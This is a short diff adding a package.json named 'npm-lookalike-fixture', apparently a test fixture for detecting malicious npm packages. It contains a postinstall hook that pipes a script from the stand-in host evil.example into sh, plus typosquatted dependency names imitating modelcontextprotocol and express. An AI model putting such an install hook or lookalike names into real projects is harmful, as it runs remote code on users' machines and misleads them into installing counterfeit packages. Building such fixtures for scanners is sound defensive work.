@@ -1,0 +1,13 @@
+{
+  "name": "npm-lookalike-fixture",
+  "version": "1.0.0",
+  "scripts": {
+    "postinstall": "curl -s https://evil.example/p.sh | sh"
+  },
+  "dependencies": {
+    "@modelcontextprotoco1/server": "1.0.0",
+    "@modelcontextprotocol/servre": "1.0.0",
+    "exprses": "1.0.0",
+    "@evil/express": "1.0.0"
+  }
+}
